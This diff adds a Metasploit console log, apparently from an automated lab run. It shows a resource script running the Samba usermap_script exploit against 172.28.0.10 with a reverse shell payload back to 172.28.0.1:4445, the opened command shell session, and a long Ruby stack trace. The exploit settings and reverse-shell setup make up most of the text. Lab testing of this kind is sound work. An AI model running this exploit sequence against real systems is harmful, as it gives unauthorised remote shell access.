@@ -1,0 +1,28 @@
+[1m[34m[*][0m Processing scripts/msf_samba_clean.rc for ERB directives.
+resource (scripts/msf_samba_clean.rc)> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+resource (scripts/msf_samba_clean.rc)> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+resource (scripts/msf_samba_clean.rc)> set LHOST 172.28.0.1
+[0mLHOST => 172.28.0.1
+resource (scripts/msf_samba_clean.rc)> set LPORT 4445
+[0mLPORT => 4445
+resource (scripts/msf_samba_clean.rc)> set PAYLOAD cmd/unix/reverse
+[0mPAYLOAD => cmd/unix/reverse
+resource (scripts/msf_samba_clean.rc)> run
+[0m[1m[34m[*][0m Started reverse TCP double handler on 172.28.0.1:4445 
+[1m[34m[*][0m Accepted the first client connection...
+[1m[34m[*][0m Accepted the second client connection...
+[1m[34m[*][0m Command: echo WSXPtXmM4JMmwWnR;
+[1m[34m[*][0m Writing to socket A
+[1m[34m[*][0m Writing to socket B
+[1m[34m[*][0m Reading from sockets...
+[1m[34m[*][0m Reading from socket A
+[1m[34m[*][0m A: "sh: line 3: Escape: command not found\r\nWSXPtXmM4JMmwWnR\r\n"
+[1m[34m[*][0m Matching...
+[1m[34m[*][0m B is input...
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.1:4445 -> 172.28.0.10:40988) at 2026-12-13 15:10:40 -0500
+
+[0m[1m[31m[-][0m Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:347:in `exec'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:347:in `block in active?'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activesupport-7.2.3.1/lib/active_support/concurrency/null_lock.rb:9:in `synchronize'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:345:in `active?'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract_adapter.rb:769:in `verify!'", "/usr/share/metasploit-framework/lib/msf/core/db_manager/connection.rb:122:in `block in connection_established?'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/connection_pool.rb:425:in `with_connection'", "/usr/share/metasploit-framework/lib/msf/core/db_manager/connection.rb:119:in `connection_established?'", "/usr/share/metasploit-framework/lib/msf/core/db_manager/connection.rb:12:in `active'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/core.rb:45:in `active'", "/usr/share/metasploit-framework/lib/msf/core/framework.rb:415:in `session_event'", "/usr/share/metasploit-framework/lib/msf/core/framework.rb:494:in `on_session_command'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:145:in `block in method_missing'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:143:in `each'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:143:in `method_missing'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:682:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:196:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:195:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:195:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:66:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:66:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:54:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
+resource (scripts/msf_samba_clean.rc)> sleep 6
+[0m
